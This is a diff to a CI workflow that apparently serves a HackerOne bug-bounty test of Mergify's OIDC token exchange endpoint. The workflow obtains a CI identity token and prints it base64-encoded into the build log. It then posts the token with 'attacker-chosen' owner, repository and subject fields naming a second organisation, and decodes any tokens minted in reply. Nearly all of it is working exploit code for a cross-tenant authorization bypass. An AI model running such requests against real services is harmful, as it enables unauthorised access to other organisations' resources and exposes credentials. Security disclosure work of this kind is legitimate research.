@@ -13,42 +13,43 @@ jobs:
           J=$(reqtok https://api.mergify.com)
           export IDT=$(echo "$J" | python3 -c "import sys,json;print(json.load(sys.stdin)['value'])")
           echo "--- id_token claims ---"
-          echo "$IDT" | cut -d. -f2 | tr '_-' '/+' | python3 -c "import sys,base64;s=sys.stdin.read().strip();s+='='*(-len(s)%4);import json;print(json.dumps(json.loads(base64.b64decode(s)),indent=1))"
+          echo "$IDT" | cut -d. -f2 | tr '_-' '/+' | python3 -c "import sys,base64,json;s=sys.stdin.read().strip();s+='='*(-len(s)%4);print(json.dumps(json.loads(base64.b64decode(s)),indent=1))"
           echo "--- id_token b64 ---"
           echo "$IDT" | base64 -w0
           echo ""
+          echo "--- LEG A: schema-exact body {id_token} only ---"
+          curl -sS -i -X POST "https://api.mergify.com/v1/ci/oidc/exchange" -H "Content-Type: application/json" -H "X-HackerOne: jay-shah" --data "$(python3 -c "import json;print(json.dumps({'id_token':'$IDT'}))")" -o legA.txt -w "HTTP %{http_code}\n"
+          cat legA.txt
+          echo ""
+          echo "--- LEG B: extra attacker-chosen org fields naming ORG-B ---"
+          curl -sS -i -X POST "https://api.mergify.com/v1/ci/oidc/exchange" -H "Content-Type: application/json" -H "X-HackerOne: jay-shah" --data "$(python3 -c "import json;print(json.dumps({'id_token':'$IDT','owner':'mhgtest-org-b','repository':'mhgtest-repo-b','subject':'repo:mhgtest-org-b@364608932/mhgtest-repo-b@1482700459:ref:refs/heads/main'}))")" -o legB.txt -w "HTTP %{http_code}\n"
+          cat legB.txt
+          echo ""
+          echo "--- LEG C: repository field only, naming ORG-B repo ---"
+          curl -sS -i -X POST "https://api.mergify.com/v1/ci/oidc/exchange" -H "Content-Type: application/json" -H "X-HackerOne: jay-shah" --data "$(python3 -c "import json;print(json.dumps({'id_token':'$IDT','repository':'mhgtest-org-b/mhgtest-repo-b'}))")" -o legC.txt -w "HTTP %{http_code}\n"
+          cat legC.txt
+          echo ""
+          echo "--- parsed bodies and minted mrt_ claims ---"
           python3 - <<'PYEOF'
-          import os, json, base64, urllib.request, urllib.error
-          IDT = os.environ["IDT"]
-          def post(body):
-              req = urllib.request.Request(
-                  "https://api.mergify.com/v1/ci/oidc/exchange",
-                  data=json.dumps(body).encode("utf-8"),
-                  headers={"Content-Type": "application/json", "X-HackerOne": "jay-shah"},
-                  method="POST")
+          import json, base64
+          for leg in ("A", "B", "C"):
+              raw = open("leg%s.txt" % leg, encoding="utf-8", errors="replace").read()
+              sep = "\r\n\r\n" if "\r\n\r\n" in raw else "\n\n"
+              body = raw.split(sep, 1)[1].strip() if sep in raw else raw
+              print("== LEG %s body ==" % leg)
+              print(body[:1500])
               try:
-                  r = urllib.request.urlopen(req)
-                  return r.status, r.read().decode("utf-8")
-              except urllib.error.HTTPError as e:
-                  return e.code, e.read().decode("utf-8")
-          print("--- LEG A: schema-exact body {id_token} only ---")
-          st, body = post({"id_token": IDT})
-          print("status:", st)
-          print(body)
-          try:
-              tok = json.loads(body)["token"]
+                  d = json.loads(body)
+              except Exception:
+                  print("(not json)")
+                  continue
+              tok = d.get("token")
+              if not tok:
+                  continue
               p = tok.split(".")[1]
               p += "=" * (-len(p) % 4)
-              print("--- LEG A minted mrt_ claims ---")
+              print("== LEG %s minted mrt_ claims ==" % leg)
               print(json.dumps(json.loads(base64.urlsafe_b64decode(p)), indent=1))
-          except Exception as ex:
-              print("no token to decode:", ex)
-          print("--- LEG B: extra attacker-chosen org fields naming ORG-B ---")
-          st, body = post({"id_token": IDT, "owner": "mhgtest-org-b", "repository": "mhgtest-repo-b", "subject": "repo:mhgtest-org-b@364608932/mhgtest-repo-b@1482700459:ref:refs/heads/main"})
-          print("status:", st)
-          print(body)
-          print("--- LEG C: repository field only, naming ORG-B repo ---")
-          st, body = post({"id_token": IDT, "repository": "mhgtest-org-b/mhgtest-repo-b"})
-          print("status:", st)
-          print(body)
+              print("== LEG %s token b64 ==" % leg)
+              print(base64.b64encode(tok.encode()).decode())
           PYEOF
